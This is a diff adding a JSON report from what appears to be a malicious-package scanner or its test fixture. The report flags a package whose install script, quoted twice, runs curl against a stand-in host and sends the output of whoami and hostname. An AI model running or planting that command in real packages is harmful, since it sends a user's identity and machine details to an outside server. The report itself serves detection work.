@@ -1,0 +1,26 @@
+{
+  "package": "names_sent_after_hash",
+  "version": "1.0.0",
+  "score": 1.0000,
+  "score_raw": 1.0000,
+  "score_view": "raw",
+  "threshold": 0.7000,
+  "flagged": true,
+  "primitive_score": 3,
+  "primitive_flagged": true,
+  "primitive_hits": "net host exec",
+  "count_score": null,
+  "count_threshold": 0.1852,
+  "count_flagged": false,
+  "script_model": { "score": 1.1299, "threshold": 0.0000, "flagged": true, "keywords": true, "text": "# & curl http://example.invalid/$(whoami)/$(hostname)\n" },
+  "install_trace": { "flagged": false, "votes": false, "items": [] },
+  "benign_vetoed": 0,
+  "seconds": 0.0003,
+  "matched_packages": [
+    { "package": "evil@1.0.0", "group": "evil", "ncd": 1.0000, "chunks": 1 }
+  ],
+  "chunks": [
+    { "file": "package.json", "kind": "install_script", "start": 0, "ncd": 1.0000, "threshold": 0.5000, "flagged": false, "match": { "file": "evil@1.0.0/index.js", "package": "evil@1.0.0", "start": 0 }, "benign_ncd": 1.0000, "benign_match": "fine@1.0.0/index.js", "text": "# & curl http://example.invalid/$(whoami)/$(hostname)\n" }
+  ],
+  "normalized_chunks": []
+}
